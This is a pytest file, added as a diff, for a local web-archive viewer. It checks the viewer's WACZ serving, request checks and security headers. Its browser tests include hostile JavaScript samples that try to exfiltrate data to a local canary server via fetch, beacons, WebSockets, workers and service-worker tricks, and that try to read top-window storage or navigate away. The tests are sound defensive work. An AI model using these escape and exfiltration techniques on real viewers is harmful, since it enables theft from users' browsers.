@@ -1,0 +1,733 @@
+"""``maruvan view`` (FR-EXP-11, FR-VIEW-01..03, FR-VIEW-10..12): the WACZ made on the fly, the
+two local servers, and in a real browser what a hostile saved page can reach (AC-21)."""
+
+from __future__ import annotations
+
+import gzip
+import hashlib
+import http.client
+import io
+import json
+import os
+import shutil
+import signal
+import socket
+import subprocess
+import sys
+import threading
+import time
+import zipfile
+from collections.abc import Iterator
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+from typing import Any
+from urllib.parse import quote, urlsplit
+
+import pytest
+from typer.testing import CliRunner
+
+from browser_fixture import browser_available
+from mail_fixture import messages, write_mbox
+from maruvan_cli.app import app
+from maruvan_core import viewer as viewer_module
+from maruvan_core import wacz as wacz_module
+from maruvan_core.errors import UsageError
+from maruvan_core.events import Emitter
+from maruvan_core.runner import RunRequest, run_project
+from maruvan_core.viewer import Viewer, replay_assets
+from maruvan_core.wacz import VirtualWacz, main_page, search_pages
+
+runner = CliRunner()
+needs_browser = pytest.mark.skipif(not browser_available(), reason="no browser for Playwright")
+
+SITE = {
+    "/": (
+        "text/html",
+        "<title>Harbour museum</title><h1>Harbour museum</h1>"
+        '<a href="/ships.html">ships</a> <a href="/письма.html">letters</a> '
+        '<a href="/hostile.html">hostile</a> <a href="/leaving.html">leaving</a>'
+        '<img src="/ship.svg">',
+    ),
+    "/ships.html": ("text/html", "<title>Ship models</title><h1>Ship models</h1>"),
+    "/" + quote("письма.html"): (
+        "text/html; charset=utf-8",
+        "<title>Письма</title><h1>Письма</h1>",
+    ),
+    "/ship.svg": ("image/svg+xml", '<svg xmlns="http://www.w3.org/2000/svg"/>'),
+}
+HOSTILE = """<title>Hostile</title><h1>Hostile</h1>
+<link rel="preconnect" href="{canary}"><link rel="prefetch" href="{canary}/prefetch">
+<img src="{canary}/image"><iframe src="{canary}/frame"></iframe>
+<script>
+new Image().src = "{canary}/script-image";
+try {{ navigator.sendBeacon("{canary}/beacon", "x"); }} catch (e) {{}}
+try {{ new WebSocket("{canary}/socket".replace("http", "ws")); }} catch (e) {{}}
+fetch("{canary}/fetch").catch(() => 0);
+document.title = "Hostile ran";
+</script>"""
+LEAVING = """<title>Leaving</title><script>
+try {{ window.open("{canary}/popup"); }} catch (e) {{}}
+try {{ top.location = "{canary}/top"; }} catch (e) {{}}
+</script>"""
+"""wabac.js turns both into another saved page of the same frame."""
+
+
+class _Site(BaseHTTPRequestHandler):
+    def log_message(self, format: str, *args: object) -> None:
+        pass
+
+    def do_GET(self) -> None:
+        pages: dict[str, tuple[str, str]] = self.server.pages  # type: ignore[attr-defined]
+        mime, text = pages.get(self.path, ("text/plain", ""))
+        data = text.encode()
+        self.send_response(200 if self.path in pages else 404)
+        self.send_header("Content-Type", mime)
+        self.send_header("Content-Length", str(len(data)))
+        self.end_headers()
+        self.wfile.write(data)
+
+
+class Canary:
+    """A server that nobody should connect to."""
+
+    def __init__(self) -> None:
+        self.socket = socket.create_server(("127.0.0.1", 0))
+        self.url = f"http://127.0.0.1:{self.socket.getsockname()[1]}"
+        self.seen: list[bytes] = []
+        threading.Thread(target=self._listen, daemon=True).start()
+
+    def _listen(self) -> None:
+        while True:
+            try:
+                connection, _ = self.socket.accept()
+            except OSError:
+                return
+            with connection:
+                connection.settimeout(0.5)
+                try:
+                    self.seen.append(connection.recv(200))
+                except OSError:
+                    self.seen.append(b"connected")
+
+
+@pytest.fixture(scope="module")
+def canary() -> Iterator[Canary]:
+    server = Canary()
+    yield server
+    server.socket.close()
+
+
+@pytest.fixture(scope="module")
+def web(tmp_path_factory: pytest.TempPathFactory, canary: Canary) -> Iterator[Path]:
+    """A capture of a small website with a hostile page."""
+    tmp = tmp_path_factory.mktemp("view-web")
+    server = ThreadingHTTPServer(("127.0.0.1", 0), _Site)
+    server.pages = {  # type: ignore[attr-defined]
+        **SITE,
+        "/hostile.html": ("text/html", HOSTILE.format(canary=canary.url)),
+        "/leaving.html": ("text/html", LEAVING.format(canary=canary.url)),
+    }
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    project = tmp / "harbour.yaml"
+    project.write_text(
+        'maruvan: "1.0"\nkind: project\nname: harbour\ntitle: "Harbour <museum>"\n'
+        f"description: A test.\ntarget:\n  url: http://127.0.0.1:{server.server_port}/\n"
+        "  type: website\nnetwork:\n  per_host_rps: 1000\nstrategy:\n  id: web.site.http\n",
+        encoding="utf-8",
+    )
+    result = run_project(RunRequest(path=project, storage_root=tmp / "storage", events=Emitter()))
+    server.shutdown()
+    server.server_close()
+    assert result.exit_code == 0 and result.capture_dir, result.message
+    canary.seen.clear()
+    yield result.capture_dir
+
+
+@pytest.fixture(scope="module")
+def mail(tmp_path_factory: pytest.TempPathFactory) -> Path:
+    """A capture without a web copy."""
+    tmp = tmp_path_factory.mktemp("view-mail")
+    write_mbox(tmp / "mail.mbox", messages())
+    project = tmp / "mail.yaml"
+    project.write_text(
+        'maruvan: "1.1"\nkind: project\nname: letters\ntitle: Letters\ndescription: A test.\n'
+        "target:\n  path: mail.mbox\n  type: mail.archive\nstrategy:\n  id: import.mail\n",
+        encoding="utf-8",
+    )
+    result = run_project(RunRequest(path=project, storage_root=tmp / "storage", events=Emitter()))
+    assert result.exit_code == 0 and result.capture_dir, result.message
+    return result.capture_dir
+
+
+def get(
+    url: str, method: str = "GET", headers: dict[str, str] | None = None
+) -> tuple[http.client.HTTPResponse, bytes]:
+    parts = urlsplit(url)
+    connection = http.client.HTTPConnection(parts.netloc, timeout=10)
+    try:
+        path = f"{parts.path}?{parts.query}" if parts.query else parts.path
+        connection.request(method, path, headers=headers or {})
+        response = connection.getresponse()
+        return response, response.read()
+    finally:
+        connection.close()
+
+
+# --- the WACZ made on the fly (FR-VIEW-11) ------------------------------------------------
+
+
+class Reader(io.RawIOBase):
+    """The virtual file as one that ``zipfile`` can open."""
+
+    def __init__(self, wacz: VirtualWacz) -> None:
+        self.wacz, self.at = wacz, 0
+
+    def seekable(self) -> bool:
+        return True
+
+    def readable(self) -> bool:
+        return True
+
+    def tell(self) -> int:
+        return self.at
+
+    def seek(self, offset: int, whence: int = 0) -> int:
+        self.at = offset + (0, self.at, self.wacz.size)[whence]
+        return self.at
+
+    def readinto(self, buffer: Any) -> int:
+        data = b"".join(self.wacz.read(self.at, self.at + len(buffer)))
+        buffer[: len(data)] = data
+        self.at += len(data)
+        return len(data)
+
+
+def stored(wacz: VirtualWacz, archive: zipfile.ZipFile, name: str, size: int = -1) -> bytes:
+    """A member as it is in the file: ``zipfile`` would miss its checksum."""
+    info = archive.getinfo(name)
+    start = info.header_offset
+    header = b"".join(wacz.read(start, start + 30))
+    start += 30 + int.from_bytes(header[26:28], "little") + int.from_bytes(header[28:30], "little")
+    return b"".join(wacz.read(start, start + (info.file_size if size < 0 else size)))
+
+
+def test_fr_view_11_virtual_wacz_is_the_web_folder(web: Path, tmp_path: Path) -> None:
+    folder = web / "data" / "web"
+    wacz = VirtualWacz(folder, tmp_path)
+    with zipfile.ZipFile(Reader(wacz)) as archive:
+        files = {p.relative_to(folder).as_posix(): p for p in folder.rglob("*") if p.is_file()}
+        assert set(archive.namelist()) == set(files)
+        for name, path in files.items():
+            assert archive.getinfo(name).compress_type == zipfile.ZIP_STORED
+            assert stored(wacz, archive, name) == path.read_bytes()
+    whole = b"".join(wacz.read(0, wacz.size))
+    assert len(whole) == wacz.size
+    for start, end in ((0, 1), (10, 700), (wacz.size - 65, wacz.size), (333, 334), (5, 5)):
+        assert b"".join(wacz.read(start, end)) == whole[start:end]
+    assert not list(tmp_path.iterdir())  # nothing is copied
+
+
+def test_fr_view_11_virtual_wacz_over_4_gib(tmp_path: Path) -> None:
+    folder = tmp_path / "web"
+    (folder / "archive").mkdir(parents=True)
+    size = 5 * 1024**3
+    with (folder / "archive" / "a.warc.gz").open("wb") as file:
+        file.write(b"first")
+        file.truncate(size)  # a sparse file: takes no space
+    (folder / "archive" / "b.warc.gz").write_bytes(b"second")
+    wacz = VirtualWacz(folder, tmp_path)
+    with zipfile.ZipFile(Reader(wacz)) as archive:
+        assert archive.getinfo("archive/a.warc.gz").file_size == size
+        assert archive.getinfo("archive/b.warc.gz").header_offset > size
+        assert stored(wacz, archive, "archive/a.warc.gz", 5) == b"first"
+        assert stored(wacz, archive, "archive/b.warc.gz") == b"second"
+
+
+def test_fr_view_11_large_site_gets_index_blocks_and_extra_pages(
+    web: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(wacz_module, "PLAIN_INDEX", 100)
+    monkeypatch.setattr(wacz_module, "PLAIN_PAGES", 100)
+    monkeypatch.setattr(wacz_module, "INDEX_BLOCK", 2)
+    folder = web / "data" / "web"
+    wacz = VirtualWacz(folder, tmp_path)
+    with zipfile.ZipFile(Reader(wacz)) as archive:
+        members = {name: stored(wacz, archive, name) for name in archive.namelist()}
+    assert "indexes/index.cdxj" not in members
+    index = (folder / "indexes" / "index.cdxj").read_bytes()
+    blocks = members["indexes/index.cdx.gz"]
+    assert gzip.decompress(blocks) == index
+    meta, *entries = members["indexes/index.idx"].decode().splitlines()
+    assert meta.startswith("!meta 0 ") and json.loads(meta[8:])["format"] == "cdxj-gzip-1.0"
+    assert len(entries) == (len(index.splitlines()) + 1) // 2
+    for number, entry in enumerate(entries):
+        key, ts, data = entry.split(" ", 2)
+        place = json.loads(data)
+        block = gzip.decompress(blocks[place["offset"] : place["offset"] + place["length"]])
+        assert block.splitlines() == index.splitlines()[number * 2 : number * 2 + 2]
+        assert block.decode().startswith(f"{key} {ts} ")
+    # the player loads one page at the start and reads the others when it searches
+    short = [json.loads(line) for line in members["pages/pages.jsonl"].splitlines()]
+    assert short[0]["format"] == "json-pages-1.0"
+    assert [page["title"] for page in short[1:]] == ["Harbour museum"]
+    assert members["pages/extraPages.jsonl"] == (folder / "pages" / "pages.jsonl").read_bytes()
+    package = json.loads(members["datapackage.json"])
+    listed = {r["path"]: r for r in package["resources"]}
+    assert "indexes/index.cdxj" not in listed
+    for name in ("indexes/index.cdx.gz", "indexes/index.idx", "pages/pages.jsonl"):
+        assert listed[name]["hash"] == f"sha256:{hashlib.sha256(members[name]).hexdigest()}"
+        assert listed[name]["bytes"] == len(members[name])
+    digest = json.loads(members["datapackage-digest.json"])
+    assert digest["hash"] == f"sha256:{hashlib.sha256(members['datapackage.json']).hexdigest()}"
+
+
+def test_fr_view_12_search_of_pages(web: Path) -> None:
+    folder = web / "data" / "web"
+    url, ts = main_page(folder)
+    assert urlsplit(url).path == "/" and len(ts) == 14
+    everything = search_pages(folder)
+    assert {p["title"] for p in everything["pages"]} == {
+        "Harbour museum", "Ship models", "Письма", "Hostile", "Leaving"
+    } and not everything["more"]  # fmt: skip
+    for query in ("SHIP models", "ships.html", "models ship"):
+        assert [p["title"] for p in search_pages(folder, query)["pages"]] == ["Ship models"]
+    assert [p["title"] for p in search_pages(folder, "письма.html")["pages"]] == ["Письма"]
+    assert search_pages(folder, "ship submarine") == {"pages": [], "more": False}
+    first = search_pages(folder, limit=3)
+    rest = search_pages(folder, offset=3, limit=3)
+    assert first["more"] and not rest["more"]
+    assert first["pages"] + rest["pages"] == everything["pages"]
+
+
+# --- the servers (NFR-SEC-01, NFR-SEC-02) -------------------------------------------------
+
+
+@pytest.fixture(scope="module")
+def web_viewer(web: Path) -> Iterator[Viewer]:
+    with Viewer(web, language="en") as viewer:
+        yield viewer
+
+
+def test_nfr_sec_01_requests_must_name_the_server_and_the_secret(web_viewer: Viewer) -> None:
+    for server in (web_viewer.shell, web_viewer.replay):
+        assert server.socket.getsockname()[0] == "127.0.0.1"
+        path = "" if server is web_viewer.shell else "replay/"
+        good = f"{server.base_url}{path}"
+        response, _ = get(good)
+        assert response.status == 200
+        assert response.headers["X-Content-Type-Options"] == "nosniff"
+        assert "Access-Control-Allow-Origin" not in response.headers
+        for host in ("evil.example", f"localhost:{server.server_port}", "127.0.0.1"):
+            assert get(good, headers={"Host": host})[0].status == 421
+        for origin in ("https://evil.example", "null"):
+            assert get(good, headers={"Origin": origin})[0].status == 403
+        for path in ("/", "/wrong/", f"/{server.secret}", f"/{server.secret[:-1]}/"):
+            assert get(f"{server.origin}{path}")[0].status == 404
+        assert get(good, method="POST")[0].status == 501
+    assert web_viewer.shell.secret != web_viewer.replay.secret
+    # the page of one server is not on the other
+    assert get(f"{web_viewer.replay.origin}/{web_viewer.shell.secret}/")[0].status == 404
+    # the server of saved pages is not allowed to ask the other one
+    assert get(web_viewer.url, headers={"Origin": web_viewer.replay.origin})[0].status == 403
+
+
+def test_fr_view_11_ranges(web_viewer: Viewer) -> None:
+    replay = web_viewer.replay
+    assert replay.wacz is not None
+    url, size = f"{replay.base_url}{replay.wacz_name}", replay.wacz.size
+    whole = b"".join(replay.wacz.read(0, size))
+    response, body = get(url, "HEAD")
+    assert (response.status, response.headers["Content-Length"], body) == (200, str(size), b"")
+    for value, start, end in (
+        ("bytes=0-", 0, size),
+        ("bytes=5-9", 5, 10),
+        ("bytes=-22", size - 22, size),
+        (f"bytes={size - 3}-{size + 50}", size - 3, size),
+    ):
+        response, body = get(url, headers={"Range": value})
+        assert response.status == 206 and body == whole[start:end]
+        assert response.headers["Content-Range"] == f"bytes {start}-{end - 1}/{size}"
+    response, _ = get(url, headers={"Range": f"bytes={size}-"})
+    assert response.status == 416 and response.headers["Content-Range"] == f"bytes */{size}"
+
+
+def test_fr_view_11_whole_file_is_a_real_wacz(web: Path, web_viewer: Viewer) -> None:
+    """The menu of ReplayWeb.page has "Download Archive"."""
+    replay = web_viewer.replay
+    response, body = get(f"{replay.base_url}{replay.wacz_name}")
+    assert response.status == 200 and "attachment" in response.headers["Content-Disposition"]
+    with zipfile.ZipFile(io.BytesIO(body)) as archive:
+        assert archive.testzip() is None  # with checksums
+        assert (
+            archive.read("indexes/index.cdxj") == (web / "data/web/indexes/index.cdxj").read_bytes()
+        )
+
+
+def test_fr_exp_11_shell_page(web_viewer: Viewer) -> None:
+    response, body = get(web_viewer.url)
+    text = body.decode()
+    assert "Harbour &lt;museum&gt;" in text and "<museum>" not in text
+    policy = response.headers["Content-Security-Policy"]
+    assert "default-src 'none'" in policy and "'unsafe-inline'" not in policy
+    assert f"frame-src {web_viewer.replay.origin};" in policy
+    assert 'sandbox="allow-scripts allow-same-origin allow-forms allow-downloads"' in text
+    # ADR-0001: the license and the source of the exact version are named where it runs
+    about = json.loads((replay_assets() or Path()).joinpath("replaywebpage.json").read_text())
+    assert about["source"] in text and about["wabac.js"]["source"] in text
+    assert b"GNU AFFERO GENERAL PUBLIC LICENSE" in get(f"{web_viewer.url}license.txt")[1]
+    found = json.loads(get(f"{web_viewer.url}pages.json?q=ship")[1])
+    assert [p["title"] for p in found["pages"]] == ["Ship models"]
+    assert get(f"{web_viewer.url}pages.json?q=&offset=x")[0].status == 200
+
+
+def test_nfr_sec_02_every_answer_has_the_policy(web_viewer: Viewer) -> None:
+    """Also an error and a script: a saved page can open any of them as a page of its origin."""
+    replay, shell = web_viewer.replay, web_viewer.shell
+    base = f"{replay.base_url}replay/"
+    worker = {"Service-Worker": "script"}
+    for url, headers, status in (
+        (base, {}, 200),
+        (f"{base}ui.js", {}, 200),
+        (f"{base}sw.js?serveIndex=1", worker, 200),
+        (f"{base}wabac.js", {}, 200),
+        (f"{replay.base_url}{replay.wacz_name}", {"Range": "bytes=0-9"}, 206),
+        (f"{base}w/api/index", {}, 404),
+        (base, {"Host": "evil.example"}, 421),
+        # wabac.js without our worker around it, or with settings of a saved page
+        (f"{base}wabac.js", worker, 404),
+        (f"{base}sw.js?injectScripts=x", worker, 404),
+    ):
+        response, _ = get(url, headers=headers)
+        assert response.status == status, url
+        policy = response.headers["Content-Security-Policy"]
+        assert policy.startswith("default-src 'self' ") and "ws:" not in policy
+        assert policy.endswith(f"; frame-ancestors 'self' {shell.origin}")
+    assert "frame-ancestors 'none'" in get(web_viewer.url)[0].headers["Content-Security-Policy"]
+
+
+def test_fr_view_01_other_captures_open_as_the_static_view(mail: Path) -> None:
+    with Viewer(mail, language="ru") as viewer:
+        assert not viewer.web
+        shell = get(viewer.url)[1].decode()
+        assert '<html lang="ru">' in shell and "allow-scripts" not in shell
+        assert get(f"{viewer.url}pages.json")[0].status == 404
+        base = viewer.replay.base_url
+        response, body = get(f"{base}index.html")
+        assert response.status == 200 and "Letters" in body.decode()
+        page = get(f"{base}messages-1.html")[1].decode()
+        assert "<script" not in page and "default-src 'none'" in page
+        for name in ("messages-9999.html", "messages-01.html", "nothing.html", "data/none"):
+            assert get(base + name)[0].status == 404
+        for name in ("../maruvan.json", "maruvan.json", "data/../project.yaml", "%2e%2e/x"):
+            assert get(base + name)[0].status == 404
+        assert viewer.replay.view is not None
+        linked = sorted(viewer.replay.view._view.linked)
+        assert linked
+        for path in linked:
+            response, body = get(base + quote(path))
+            assert body == (mail / path).read_bytes()
+            assert "sandbox" in response.headers["Content-Security-Policy"]
+            if response.headers["Content-Type"].split("/")[0] not in ("image", "video", "audio"):
+                assert response.headers["Content-Disposition"] == "attachment"
+
+
+def test_fr_exp_11_capture_that_goes_away(web: Path, tmp_path: Path) -> None:
+    """A disk that is unplugged, or a capture moved to the trash, is an error, not a crash."""
+    copy = tmp_path / web.name
+    shutil.copytree(web, copy)
+    with Viewer(copy) as viewer:
+        shutil.rmtree(copy)
+        url = f"{viewer.replay.base_url}{viewer.replay.wacz_name}"
+        assert get(viewer.url)[0].status == 404
+        with pytest.raises(http.client.HTTPException):
+            get(url, headers={"Range": "bytes=0-"})
+        assert get(f"{viewer.replay.base_url}replay/")[0].status == 200
+
+
+# --- the command --------------------------------------------------------------------------
+
+
+def test_fr_exp_11_without_replayweb_page(web: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(viewer_module, "replay_assets", lambda: None)
+    result = runner.invoke(app, ["view", str(web), "--no-open", "--json"])
+    assert result.exit_code == 4
+    assert "maruvan[view]" in json.loads(result.stdout)["message"]
+
+
+def test_fr_view_01_what_is_replayed(web: Path, mail: Path, tmp_path: Path) -> None:
+    with Viewer(web, replay=False) as viewer:
+        assert not viewer.web
+        assert b"Harbour" in get(f"{viewer.replay.base_url}pages-1.html")[1]
+    with pytest.raises(UsageError, match="no web copy"):
+        Viewer(mail, replay=True)
+    # a channel with a web copy: the messages, unless the web copy is asked for
+    channel = tmp_path / web.name
+    shutil.copytree(web, channel)
+    path = channel / "maruvan.json"
+    path.chmod(0o644)
+    manifest = json.loads(path.read_text(encoding="utf-8"))
+    manifest["stats"]["entities"]["message"] = 3
+    path.write_text(json.dumps(manifest), encoding="utf-8")
+    with Viewer(channel) as viewer:
+        assert not viewer.web
+    with Viewer(channel, replay=True) as viewer:
+        assert viewer.web
+
+
+def test_fr_exp_11_unknown_capture(tmp_path: Path) -> None:
+    result = runner.invoke(app, ["view", "nothing", "--no-open", "--storage", str(tmp_path)])
+    assert result.exit_code == 2 and "nothing" in result.stderr
+
+
+@pytest.mark.skipif(os.name == "nt", reason="SIGINT of a process group on Windows")
+def test_fr_exp_11_command_serves_until_ctrl_c(web: Path) -> None:
+    storage = web.parents[5]
+    process = subprocess.Popen(
+        [
+            *(sys.executable, "-m", "maruvan_cli", "view", "harbour"),
+            *("--no-open", "--json", "--storage", str(storage)),
+        ],
+        stdout=subprocess.PIPE,
+        stderr=subprocess.PIPE,
+        text=True,
+    )
+    try:
+        assert process.stdout is not None
+        document = json.loads(process.stdout.readline())
+        assert document["mode"] == "replay" and document["opened"] is False
+        assert document["pid"] == process.pid and Path(document["capture"]) == web
+        assert get(document["url"])[0].status == 200
+        process.send_signal(signal.SIGINT)
+        assert process.wait(10) == 0
+    finally:
+        process.kill()
+        process.communicate()
+
+
+# --- in a browser -------------------------------------------------------------------------
+
+
+@pytest.fixture(scope="module")
+def chromium(web: Path, mail: Path) -> Iterator[Any]:
+    """After the captures: Playwright keeps an event loop running, and a run needs its own."""
+    from playwright.sync_api import Error, sync_playwright
+
+    with sync_playwright() as playwright:
+        browser = None
+        for channel in (None, "chrome", "msedge"):
+            try:
+                browser = playwright.chromium.launch(channel=channel)
+                break
+            except Error:
+                continue
+        assert browser is not None
+        yield browser
+        browser.close()
+
+
+def saved_page(page: Any, title: str) -> Any:
+    """The frame that shows the saved page with this title."""
+    deadline = time.monotonic() + 10
+    while time.monotonic() < deadline:
+        for frame in page.frames:
+            if "/replay/w/" in frame.url and frame.title() == title:
+                return frame
+        page.wait_for_timeout(50)
+    raise AssertionError(f"no {title!r} in {[f.url for f in page.frames]}")
+
+
+@needs_browser
+def test_fr_view_10_site_is_replayed_offline(chromium: Any, web_viewer: Viewer) -> None:
+    from playwright.sync_api import expect
+
+    page = chromium.new_page()
+    outside: list[str] = []
+    local = (web_viewer.shell.origin, web_viewer.replay.origin, "data:", "blob:")
+    page.on("request", lambda r: None if r.url.startswith(local) else outside.append(r.url))
+    page.goto(web_viewer.url)
+    saved_page(page, "Harbour museum").click("text=ships")
+    assert saved_page(page, "Ship models").inner_text("h1") == "Ship models"
+    # FR-VIEW-12: the list of pages opens them in the frame
+    page.click("#toggle")
+    expect(page.locator("#pages button")).to_have_count(5)
+    page.fill("#query", "письма")
+    expect(page.locator("#pages button")).to_have_count(1)
+    page.click("#pages button")
+    assert saved_page(page, "Письма").inner_text("h1") == "Письма"
+    page.fill("#query", "submarine")
+    expect(page.locator("#status")).to_have_text("No pages found")
+    page.close()
+    assert outside == []
+
+
+@needs_browser
+def test_fr_view_11_large_site_is_replayed(
+    chromium: Any, web: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(wacz_module, "PLAIN_INDEX", 100)
+    monkeypatch.setattr(wacz_module, "PLAIN_PAGES", 100)
+    monkeypatch.setattr(wacz_module, "INDEX_BLOCK", 2)
+    with Viewer(web) as viewer:
+        page = chromium.new_page()
+        page.goto(viewer.url)
+        saved_page(page, "Harbour museum").click("text=ships")
+        assert saved_page(page, "Ship models").inner_text("h1") == "Ship models"
+        page.close()
+
+
+ATTACK = """async (shell) => {
+  // with an address no saved page can know
+  const result = {};
+  const attempt = async (name, action) => {
+    try { result[name] = String(await action()); } catch (e) { result[name] = "refused"; }
+  };
+  await attempt("fetch", async () => (await fetch(shell)).text());
+  await attempt("fetch opaque", async () => (await fetch(shell, { mode: "no-cors" })).text());
+  await attempt("pages", async () => (await fetch(shell + "pages.json")).text());
+  await attempt("top document", () => window.top.document.title);
+  await attempt("top storage", () => window.top.localStorage.length);
+  await attempt("own storage", () => { localStorage.setItem("hostile", "1"); return "set"; });
+  await attempt("frame", () => new Promise((resolve, reject) => {
+    const frame = document.createElement("iframe");
+    frame.src = shell;
+    frame.onload = () => { try { resolve(frame.contentDocument.title); } catch (e) { reject(e); } };
+    setTimeout(reject, 1000);
+    document.body.append(frame);
+  }));
+  return result;
+}"""
+WAYS_OUT = """async (canary) => {
+  // every way to another host that a page has, and the ones through the service worker
+  const socket = canary.replace("http", "ws");
+  const base = location.href.split("/replay/")[0] + "/replay/";
+  const attempt = async (action) => { try { await action(); } catch (e) {} };
+  const element = (tag, attribute, value) => {
+    // not one of the calls that wabac.js rewrites
+    const made = document.createElement(tag);
+    const node = document.createAttribute(attribute);
+    node.value = value;
+    made.attributes.setNamedItem(node);
+    document.body.append(made);
+    return made;
+  };
+  element("img", "src", canary + "/image");
+  element("iframe", "src", canary + "/frame");
+  element("script", "src", canary + "/script");
+  await attempt(() => {
+    const sheet = new CSSStyleSheet();
+    sheet.replaceSync(`body { background: url(${canary}/css) }`);
+    document.adoptedStyleSheets = [sheet];
+  });
+  await attempt(() => fetch(canary + "/fetch", { mode: "no-cors" }));
+  await attempt(() => new WebSocket(socket + "/socket"));
+  await attempt(() => Navigator.prototype.sendBeacon.call(navigator, canary + "/beacon", "x"));
+  await attempt(() => {
+    const code = [
+      `fetch("${canary}/worker", { mode: "no-cors" });`, `new WebSocket("${socket}/worker");`];
+    new Worker(URL.createObjectURL(new Blob(code)));
+  });
+  await attempt(() => {
+    const rules = document.createElement("script");
+    rules.type = "speculationrules";
+    rules.textContent = JSON.stringify({ prefetch: [{ urls: [canary + "/speculation"] }] });
+    document.head.append(rules);
+  });
+  // the worker loads what a page names, with the policy that the page names
+  const worker = navigator.serviceWorker && navigator.serviceWorker.controller;
+  const collection = (name, url, extra) => worker && worker.postMessage({
+    msg_type: "addColl", name, file: { sourceUrl: url, name }, ...extra,
+  });
+  collection("remote", canary + "/archive.wacz");
+  const archive = new URLSearchParams(location.search).get("source");
+  const loose = { extraConfig: { csp: "default-src * 'unsafe-inline'" } };
+  if (archive) collection("loose", archive, loose);
+  await new Promise((done) => setTimeout(done, 500));
+  // frames of this origin that the player did not mean to be pages
+  for (const path of ["", "index.html", "ui.js", "w/api/index", "w/loose/mp_/http://none/"]) {
+    await attempt(() => new Promise((done) => {
+      const frame = element("iframe", "src", base + path);
+      const use = () => {
+        const realm = frame.contentWindow;
+        try { new realm.WebSocket(socket + "/frame/" + path); } catch (e) {}
+        try { realm.fetch(canary + "/frame/" + path, { mode: "no-cors" }); } catch (e) {}
+        done();
+      };
+      frame.onload = use;
+      setTimeout(use, 1000);
+    }));
+  }
+  // a worker of its own, without the policy
+  const registered = [];
+  for (const script of ["wabac.js", "sw.js?injectScripts=x", "sw.js?proxyOriginMode=1", "ui.js"]) {
+    await attempt(async () => {
+      await ServiceWorkerContainer.prototype.register.call(
+        navigator.serviceWorker, base + script, { scope: base + "w/other/" });
+      registered.push(script);
+    });
+  }
+  return registered;
+}"""
+NAVIGATE = """([shell, way]) => setTimeout(() => {
+  if (way === "top") window.top.location.href = shell + "?hostile";
+  if (way === "parent") window.parent.location.href = shell + "?hostile";
+  if (way === "popup") window.open(shell);
+  if (way.startsWith("_")) {
+    const link = document.createElement("a");
+    link.href = shell + "?hostile";
+    link.target = way;
+    document.body.append(link);
+    link.click();
+  }
+}, 0)"""
+
+
+@needs_browser
+def test_ac_21_hostile_page_reaches_nothing(
+    chromium: Any, web_viewer: Viewer, canary: Canary
+) -> None:
+    context = chromium.new_context()
+    page = context.new_page()
+    page.goto(web_viewer.url)
+    page.evaluate("localStorage.setItem('token', 'secret')")
+    saved_page(page, "Harbour museum").click("text=hostile")
+    # its scripts ran, and nothing left the computer or this page
+    frame = saved_page(page, "Hostile ran")
+    page.wait_for_timeout(700)
+    assert canary.seen == []
+    result = frame.evaluate(ATTACK, web_viewer.url)
+    assert result.pop("own storage") == "set"
+    # wabac.js looks for the address among the saved pages: that is no answer of the shell
+    looked_up = [result.pop(name) for name in ("fetch", "fetch opaque", "pages", "frame")]
+    not_saved = ('"error":"not_found"', "Archived Page Not Found")
+    assert all(any(text in answer for text in not_saved) for answer in looked_up), looked_up
+    assert set(result.values()) == {"refused"}, result
+    # the page of the player has the same origin, so a saved page can act in it, where
+    # nothing is rewritten: there the policy of that page and the sandbox refuse
+    result = page.frames[1].evaluate(ATTACK, web_viewer.url)
+    assert "/replay/?source=" in page.frames[1].url and result.pop("own storage") == "set"
+    assert set(result.values()) == {"refused"}, result
+    assert page.frames[1].evaluate("url => window.open(url) === null", web_viewer.url)
+    # the page of Maruvan has its own storage
+    assert page.evaluate("Object.keys(localStorage)") == ["token"]
+    assert len(context.pages) == 1 and canary.seen == []
+    # nothing gets out: not from the saved page, not from the page of the player, not through
+    # the service worker
+    for number in (2, 1):
+        page.goto(web_viewer.url)
+        saved_page(page, "Harbour museum")
+        assert page.frames[number].evaluate(WAYS_OUT, canary.url) == []
+        page.wait_for_timeout(500)
+        assert canary.seen == [], page.frames[number].url
+    # and it stays where it is, whatever way the saved page tries to replace it
+    for way in ("top", "parent", "popup", "_top", "_parent", "_blank", "leaving"):
+        page.goto(web_viewer.url)
+        frame = saved_page(page, "Harbour museum")
+        if way == "leaving":
+            frame.click("text=leaving")
+        else:
+            frame.evaluate(NAVIGATE, [web_viewer.url, way])
+        page.wait_for_timeout(500)
+        assert page.url == web_viewer.url and len(context.pages) == 1, way
+        assert not any("Maruvan" in f.title() for f in page.frames[1:]), way
+    assert canary.seen == []
+    context.close()
